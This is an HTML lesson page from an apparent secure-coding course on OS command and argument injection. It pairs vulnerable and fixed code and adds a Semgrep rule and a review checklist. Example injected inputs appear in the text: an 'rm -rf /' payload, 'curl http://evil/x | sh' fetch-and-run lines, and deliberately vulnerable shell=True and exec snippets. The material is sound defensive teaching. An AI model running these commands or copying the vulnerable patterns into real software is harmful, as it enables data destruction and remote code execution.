@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>OS Command &amp; Argument Injection — Sentinel</title>
+  <meta name="description" content="When user input reaches a shell, small mistakes become remote code execution; here is how to see it and stop it." />
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f2545b' d='M12 2 4 5v6c0 5 3.4 8.5 8 11 4.6-2.5 8-6 8-11V5z'/%3E%3C/svg%3E" />
+  <link rel="stylesheet" href="../assets/theme.css" />
+</head>
+<body data-page="lesson" data-lesson="command-injection">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header id="appbar"></header>
+
+  <div class="layout">
+    <aside id="sidebar" class="sidebar" aria-label="Course navigation"></aside>
+
+    <main id="main" class="doc">
+      <nav id="breadcrumb" aria-label="Breadcrumb"></nav>
+      <div class="doc-head">
+        <h1>OS Command &amp; Argument Injection</h1>
+        <div id="lesson-meta"></div>
+      </div>
+
+      <article class="prose">
+        <section id="tldr">
+          <p class="lead"><strong>Hand a string to a shell and you have handed the attacker your server.</strong> When user input reaches an operating-system command, the smallest slip — one unescaped space, one <code>;</code>, one leading <code>-</code> — turns a feature into remote code execution. This is the same source → sink bug as SQL injection, but the interpreter is the OS itself, so the blast radius is the whole machine. Learn to spot the shell in your code, and learn the one fix that removes it.</p>
+        </section>
+
+        <section id="how-it-works">
+          <h2>How it works</h2>
+          <p>Your program often needs to run another program: resize an image, ping a host, convert a PDF. To do that it asks the operating system to start a process. There are two very different ways to ask, and the difference <em>is</em> the vulnerability.</p>
+          <p>The dangerous way asks a <strong>shell</strong> (<code>/bin/sh</code>, <code>cmd.exe</code>) to parse a command line. A shell is a full language interpreter: it splits words on spaces, expands <code>$variables</code>, runs anything between <code>$(...)</code> or backticks, and chains commands with <code>;</code>, <code>|</code>, <code>&amp;&amp;</code>, and <code>&gt;</code>. When you build that command line by pasting user input into a string, every one of those metacharacters becomes available to the attacker.</p>
+          <p>Consider a "ping this host" feature where <code>host</code> comes straight from the request:</p>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code>ping -c 1 <span>example.com</span>       # what you meant</code></pre>
+          </div>
+          <p>The attacker submits the host <code>example.com; rm -rf / --no-preserve-root</code>. String concatenation hands the shell:</p>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code>ping -c 1 example.com; rm -rf / --no-preserve-root</code></pre>
+          </div>
+          <p>The <code>;</code> ends the ping and starts a second command the shell runs with your process's privileges. Other separators do the same job: <code>host &amp;&amp; curl http://evil/x | sh</code> downloads and runs a payload; <code>host$(id)</code> injects command substitution. This is <strong>command injection</strong> — the input broke out of the argument and became a new command.</p>
+          <div class="callout warn">
+            <div class="callout-title">Argument injection is the quieter sibling</div>
+            Even when there is <em>no shell</em> and the input stays inside a single argument, an attacker who controls that argument can still smuggle in <strong>options</strong>. Passing an attacker-controlled string as a filename to <code>tar</code>, <code>curl</code>, <code>ssh</code>, <code>git</code>, or <code>ffmpeg</code> lets them slip a value that starts with <code>-</code> and be read as a flag — <code>--upload-file</code>, <code>-o</code>, <code>-e</code>. That is <strong>argument injection</strong> (<a href="https://cwe.mitre.org/data/definitions/88.html" target="_blank" rel="noopener">CWE-88</a>), and avoiding the shell alone does not stop it.
+          </div>
+          <p>The framing is identical to every other injection: an untrusted <strong>source</strong> reaches a command <strong>sink</strong> without being kept separate from the command's structure. Hold that picture — see <a href="trust-boundaries.html">Trust Boundaries</a> and compare with <a href="sql-injection.html">SQL Injection</a>.</p>
+        </section>
+
+        <section id="lab">
+          <h2>In code: vulnerable → fixed</h2>
+          <p>The bug wears different clothes in each language, but the tell is constant: <strong>user input flowing into an API that starts a process through a shell</strong>. Train your eye on the shape.</p>
+
+          <h3>Python — subprocess with <code>shell=True</code></h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">net.py</span><span class="lang">python</span></div>
+              <pre><code>import subprocess
+
+def ping(host):        # host from request.args — untrusted
+    # shell=True hands the whole string to /bin/sh
+    out = subprocess.check_output(
+        f"ping -c 1 {host}", shell=True)
+    return out</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">net.py</span><span class="lang">python</span></div>
+              <pre><code>import subprocess
+
+def ping(host):
+    # no shell; host is one argv element, never parsed as code
+    out = subprocess.check_output(
+        ["ping", "-c", "1", "--", host])
+    return out</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> <code>shell=True</code> anywhere, or a command passed as a single string instead of a list. The fix passes an <strong>argv list</strong> — the OS starts <code>ping</code> directly and <code>host</code> can never be re-parsed. The <code>--</code> ends option parsing so a hostile <code>host</code> starting with <code>-</code> is still treated as data.</p></div>
+
+          <h3>Node.js — <code>exec</code> vs <code>execFile</code></h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">thumb.js</span><span class="lang">javascript</span></div>
+              <pre><code>const { exec } = require("child_process");
+
+app.get("/thumb", (req, res) =&gt; {
+  const file = req.query.file;
+  // exec() runs the string in a shell
+  exec(`convert ${file} -resize 100x100 out.png`,
+    (e) =&gt; res.sendStatus(e ? 500 : 200));
+});</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">thumb.js</span><span class="lang">javascript</span></div>
+              <pre><code>const { execFile } = require("child_process");
+
+app.get("/thumb", (req, res) =&gt; {
+  const file = req.query.file;
+  // execFile: no shell, args passed as an array
+  execFile("convert", [file, "-resize", "100x100", "out.png"],
+    (e) =&gt; res.sendStatus(e ? 500 : 200));
+});</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> <code>exec(</code> / <code>execSync(</code> with a template literal, or <code>spawn(cmd, {shell: true})</code>. Backticks inside <code>exec()</code> are a five-second red flag. Prefer <code>execFile</code>/<code>spawn</code> with an args array and no <code>shell</code> option.</p></div>
+
+          <h3>Java — <code>Runtime.exec</code> with a shell wrapper</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">Report.java</span><span class="lang">java</span></div>
+              <pre><code>String cmd = "sh -c 'wkhtmltopdf " + url + " out.pdf'";
+Process p = Runtime.getRuntime().exec(cmd);
+// url = "x http://evil/#'; curl evil|sh; '" -&gt; RCE</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">Report.java</span><span class="lang">java</span></div>
+              <pre><code>ProcessBuilder pb = new ProcessBuilder(
+    "wkhtmltopdf", "--", url, "out.pdf");
+pb.redirectErrorStream(true);
+Process p = pb.start();   // no shell, url is one argument</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> a command string built with <code>+</code> and handed to <code>Runtime.exec</code>, especially one that starts with <code>sh -c</code>, <code>bash -c</code>, or <code>cmd /c</code>. Wrapping a real program in a shell re-opens every metacharacter you thought you avoided. Use <code>ProcessBuilder</code> with separate arguments and <code>--</code>.</p></div>
+        </section>
+
+        <section id="finding">
+          <h2>Finding it in a source review</h2>
+          <p>Command-injection review is a <strong>sink hunt</strong>: enumerate every place the code starts a process, then walk backwards to ask whether untrusted data reaches it and whether a shell is involved. See <a href="taint-mapping.html">Taint Mapping</a> for the general technique.</p>
+
+          <h4>1. Inventory the sinks</h4>
+          <p>Grep for the process-spawning APIs across your stack, then read each hit:</p>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code># process-launch APIs + shell wrappers across common stacks
+rg -n "os\.system|subprocess\.|popen|shell=True|child_process|\bexec\(|execSync|spawn|Runtime\.getRuntime|ProcessBuilder|exec\.Command|system\(|`.*`|sh -c|bash -c|cmd /c" \
+  --type-add 'code:*.{py,js,ts,java,go,rb,php,c,cpp}' -tcode</code></pre>
+          </div>
+
+          <h4>2. Flag the dangerous shapes</h4>
+          <p>Most true positives share one of these shapes reaching a sink:</p>
+          <div class="table-wrap">
+            <table>
+              <thead><tr><th>Shape</th><th>Example</th><th>Verdict</th></tr></thead>
+              <tbody>
+                <tr><td>Input in a shell string</td><td><code>shell=True</code>, <code>exec(`... ${'{x}'}`)</code>, <code>sh -c "... " + x</code></td><td class="diff-advanced">Almost always a bug</td></tr>
+                <tr><td>argv list, no shell</td><td><code>execFile("cmd", [x])</code>, <code>ProcessBuilder("cmd", x)</code></td><td class="diff-intro">Safe from command injection</td></tr>
+                <tr><td>Input as an argument to a flexible tool</td><td><code>curl</code>, <code>tar</code>, <code>ssh</code>, <code>git</code> arg from input</td><td class="diff-core">Check for argument injection — add <code>--</code>, reject leading <code>-</code></td></tr>
+                <tr><td>Dynamic program name</td><td>the executable itself comes from input</td><td class="diff-core">Needs an allow-list of known binaries</td></tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h4>3. Encode the pattern as a Semgrep rule</h4>
+          <p>Turn the tell into a rule so it fires on every future PR. This one flags <code>subprocess</code> calls that enable the shell:</p>
+          <div class="code" data-lang="yaml">
+            <div class="code-bar"><span class="file">py-shell-true.yml</span><span class="lang">yaml</span></div>
+            <pre><code>rules:
+  - id: python-subprocess-shell-true
+    languages: [python]
+    severity: ERROR
+    message: &gt;
+      subprocess called with shell=True. The command string is
+      parsed by /bin/sh; user input can inject extra commands.
+      Pass an argument list and omit shell=True instead.
+    patterns:
+      - pattern-either:
+          - pattern: subprocess.$FN(..., shell=True, ...)
+          - pattern: subprocess.$FN($CMD, shell=True, ...)
+      - metavariable-pattern:
+          metavariable: $FN
+          patterns:
+            - pattern-either:
+                - pattern: run
+                - pattern: call
+                - pattern: check_call
+                - pattern: check_output
+                - pattern: Popen</code></pre>
+          </div>
+          <p>See <a href="semgrep.html">Writing Semgrep Rules</a> to extend this into taint mode, which follows a request parameter all the way to the sink and cuts false positives dramatically.</p>
+        </section>
+
+        <section id="fixing">
+          <h2>Fixing it</h2>
+          <ul>
+            <li><strong>Don't call the shell.</strong> Use the array/argv form of your process API (<code>subprocess.run([...])</code>, <code>execFile</code>, <code>ProcessBuilder</code>, Go's <code>exec.Command</code>). The OS starts the target program directly and each argument is delivered as opaque data — no splitting, no substitution, no chaining. This removes command injection in the overwhelming majority of cases.</li>
+            <li><strong>Skip the process entirely when a library exists.</strong> Resizing an image, parsing JSON, making an HTTP request, or compressing a file all have native libraries. A function call has no command line to inject into.</li>
+            <li><strong>Stop option injection with <code>--</code> and validation.</strong> Where a tool accepts one, put <code>--</code> before user-controlled arguments so nothing after it is read as a flag. Additionally reject values that start with <code>-</code>, or prefix relative paths with <code>./</code>. This is the fix for argument injection.</li>
+            <li><strong>Validate against an allow-list.</strong> If the input is a hostname, an ID, or a filename, constrain it to a strict pattern (e.g. <code>^[A-Za-z0-9._-]+$</code>) and reject everything else. Never build the allow-list as a <em>block</em>-list of "bad characters" — you will miss some.</li>
+            <li><strong>Defense in depth.</strong> Run the process with least privilege, a locked-down working directory, a timeout, and no inherited secrets in the environment. It will not stop injection, but it caps the blast radius. See <a href="security-principles.html">Security Principles</a>.</li>
+          </ul>
+          <div class="callout danger">
+            <div class="callout-title">Escaping and blocklists are not the fix</div>
+            Trying to sanitize input for the shell — stripping <code>;</code>, <code>|</code>, <code>&amp;</code>, backticks, or wrapping it in quotes — is a losing game. Shell quoting has corner cases (newlines, <code>$'...'</code>, locale-dependent word splitting, Windows <code>cmd.exe</code> parsing that differs from <code>sh</code>), and one missed metacharacter is full RCE. Helpers like <code>shlex.quote</code> are a fallback for when you truly cannot avoid a shell, <em>not</em> a substitute for using the argv form. Remove the shell and the problem disappears; escaping only tries to outrun it.
+          </div>
+        </section>
+
+        <section id="real-world">
+          <h2>Real-world</h2>
+          <p>OS command injection is catalogued as <a href="https://cwe.mitre.org/data/definitions/78.html" target="_blank" rel="noopener">CWE-78</a>, with the argument-injection variant as <a href="https://cwe.mitre.org/data/definitions/88.html" target="_blank" rel="noopener">CWE-88</a>. Both sit under OWASP's <strong>A03:2021 – Injection</strong>. It stays common because shelling out is the <em>convenient</em> way to reuse an existing tool, and the convenient call (a single command string) is exactly the vulnerable one.</p>
+          <ul>
+            <li><strong>Shellshock (2014)</strong> was command injection at scale: a bug in how Bash parsed environment variables let attackers append commands after a crafted function definition. Because web servers passed request data into the environment before invoking Bash CGI scripts, a single HTTP header became remote code execution across millions of systems.</li>
+            <li><strong>Log4Shell-era tooling</strong> and countless router, NAS, and IoT advisories share the same root cause: a web parameter (a filename, a ping target, a firmware URL) concatenated into a shell command in device firmware. Command injection consistently appears in vendor advisories for embedded and network gear.</li>
+            <li>Argument injection is under-appreciated: passing an attacker-controlled string to <code>git</code>, <code>curl</code>, or <code>ssh</code> as an "argument" has repeatedly enabled file reads and code execution via option smuggling, even with no shell in sight.</li>
+          </ul>
+        </section>
+
+        <section id="quiz">
+          <h2>Self-check</h2>
+          <details class="quiz">
+            <summary>Why does passing an argument <em>list</em> stop command injection when escaping the string does not?</summary>
+            <div class="answer">The list form asks the OS to start the target program directly (via <code>execve</code>), delivering each element as a separate, literal argument. There is no shell to split words, expand variables, or interpret <code>;</code> and <code>|</code>, so metacharacters in the input are just bytes in an argument. Escaping keeps everything in one string handed to a shell and tries to neutralize every dangerous character — a game you lose to one missed corner case. The list form removes the interpreter; escaping only tries to tame it.</div>
+          </details>
+          <details class="quiz">
+            <summary>You removed the shell and pass user input as one argument to <code>curl</code>. Are you safe?</summary>
+            <div class="answer">Not necessarily. You have stopped <em>command</em> injection but not <em>argument</em> injection. If the input can start with <code>-</code>, it may be read as an option — <code>-o /path</code> to write a file, <code>--config</code> to load attacker settings. Put <code>--</code> before user arguments where the tool supports it, and reject values beginning with <code>-</code> (or prefix paths with <code>./</code>).</div>
+          </details>
+          <details class="quiz">
+            <summary>A reviewer sees <code>subprocess.run(cmd)</code> where <code>cmd</code> is a Python list. Is <code>shell=True</code> missing a bug, or is this fine?</summary>
+            <div class="answer">With a list and no <code>shell=True</code>, this is the safe form — each list element is one argv entry. The bug appears when someone passes a single string <em>and</em> <code>shell=True</code>, or builds the list's first element from concatenated input, or later "fixes a quoting issue" by switching to <code>shell=True</code>. Watch for that flag specifically.</div>
+          </details>
+        </section>
+
+        <section id="checklist">
+          <h2>Review checklist</h2>
+          <ul class="checklist interactive" data-checklist>
+            <li><span>Every process-launch sink (<code>system</code>, <code>popen</code>, <code>subprocess</code>, <code>exec</code>/<code>spawn</code>, <code>Runtime.exec</code>, <code>ProcessBuilder</code>, <code>exec.Command</code>) has been inventoried.</span></li>
+            <li><span>No call enables a shell: no <code>shell=True</code>, no <code>exec(</code>/<code>execSync(</code> on a string, no <code>{shell:true}</code>, no <code>sh -c</code> / <code>bash -c</code> / <code>cmd /c</code> wrappers.</span></li>
+            <li><span>Commands are passed as an argv <strong>list/array</strong>, with the program name fixed (not taken from input) or resolved through an allow-list.</span></li>
+            <li><span>User-controlled arguments to flexible tools (<code>curl</code>, <code>tar</code>, <code>git</code>, <code>ssh</code>, <code>ffmpeg</code>) are guarded against option smuggling with <code>--</code> and a leading-<code>-</code> rejection.</span></li>
+            <li><span>Input that must reach a command is validated against a strict allow-list pattern, not a blocklist of "bad characters".</span></li>
+            <li><span>Where shelling out is truly unavoidable, a native library was ruled out first and <code>shlex.quote</code>-style quoting is applied as a fallback only.</span></li>
+            <li><span>The spawned process runs with least privilege, a timeout, and a controlled environment/working directory to cap blast radius.</span></li>
+          </ul>
+        </section>
+
+        <section id="takeaways">
+          <h2>Key takeaways</h2>
+          <ul>
+            <li>Command injection is untrusted <strong>data</strong> interpreted as OS <strong>commands</strong> — a source reaching a process sink through a shell, with the whole machine as the blast radius.</li>
+            <li>The universal tell in review is a <strong>shell invocation with user input</strong> (<code>shell=True</code>, <code>exec("...")</code>, <code>sh -c</code>); the universal fix is to <strong>pass an argv list and drop the shell</strong>.</li>
+            <li>Removing the shell is not the end: <strong>argument injection</strong> still smuggles options — use <code>--</code> and reject leading dashes.</li>
+            <li>Prefer a <strong>native library</strong> over any child process; validate with <strong>allow-lists</strong>, never blocklists.</li>
+            <li>Encode the pattern as a <strong>Semgrep rule</strong> so the bug cannot silently return.</li>
+          </ul>
+          <p class="dim">Further reading: <a href="https://cwe.mitre.org/data/definitions/78.html" target="_blank" rel="noopener">CWE-78</a> · <a href="https://cwe.mitre.org/data/definitions/88.html" target="_blank" rel="noopener">CWE-88</a> · <a href="https://owasp.org/Top10/A03_2021-Injection/" target="_blank" rel="noopener">OWASP A03:2021</a> · <a href="https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP OS Command Injection Defense Cheat Sheet</a></p>
+        </section>
+      </article>
+
+      <div id="complete-bar"></div>
+      <div id="pager"></div>
+      <div id="related"></div>
+    </main>
+
+    <nav id="toc" class="toc" aria-label="On this page"></nav>
+  </div>
+
+  <script src="../assets/curriculum.js"></script>
+  <script src="../assets/search-index.js" onerror="this.dataset.missing=1"></script>
+  <script src="../assets/app.js"></script>
+</body>
+</html>
